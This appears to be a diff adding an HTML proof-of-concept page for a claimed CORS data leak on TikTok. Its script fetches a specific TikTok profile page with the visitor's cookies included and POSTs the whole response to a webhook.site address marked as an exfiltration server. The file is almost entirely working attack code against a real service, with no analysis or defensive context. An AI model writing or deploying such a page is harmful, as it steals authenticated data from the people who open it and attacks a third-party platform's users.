@@ -1,0 +1,30 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <title>POC – TikTok CORS Leak</title>
+</head>
+<body>
+  <h1>Testing CORS Leak</h1>
+  <pre id="output">Loading...</pre>
+
+  <script>
+    fetch("https://www.tiktok.com/@qaz_kolesa", {
+      credentials: "include"
+    })
+    .then(res => res.text())
+    .then(data => {
+      document.getElementById("output").textContent = "Data fetched!\n\n" + data.slice(0, 500);
+      
+      // Send to your exfil server (replace with your domain)
+      fetch("https://webhook.site/YOUR-ID", {
+        method: "POST",
+        headers: { "Content-Type": "text/plain" },
+        body: data
+      });
+    })
+    .catch(err => {
+      document.getElementById("output").textContent = "Error: " + err;
+    });
+  </script>
+</body>
+</html>
